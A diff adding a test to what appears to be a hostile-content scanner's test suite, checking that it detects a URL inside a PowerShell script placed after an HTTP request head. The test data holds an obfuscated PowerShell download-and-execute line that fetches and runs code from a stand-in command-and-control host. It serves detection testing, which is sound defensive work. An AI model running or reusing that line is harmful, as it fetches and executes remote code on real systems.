@@ -247,6 +247,13 @@ test('second-hand: hostile heads (a megabyte of header lines, a line of a megaby
   assert.ok(r && bodyLines.slice(r.cut).startsWith('line'), 'an answer past the request body\'s bound is not looked for');
 });
 
+test('second-hand: PowerShell and cmd.exe read a file with a head whole (their interpreters run past lines that fail)', async () => {
+  const ps = 'GET / HTTP/1.1\nHost: www.example.invalid\n\n$u = "ht" + "tps://c2.exa" + "mple.invalid/next"; iex (New-Object Net.WebClient).DownloadString($u)\n';
+  const { findings } = await scan(ps, { formatTag: 'ps1' });
+  assert.ok(holds(findings, URL), 'the PowerShell evaluator read it');
+  assert.equal(L.SecondHand.http('GET / HTTP/1.1\n$env:x=1; iex $x\n\nbody'), null, 'a script line is not a header');
+});
+
 // ── TypeScript ───────────────────────────────────────────────────────────
 
 test('typescript: named and not run', async () => {
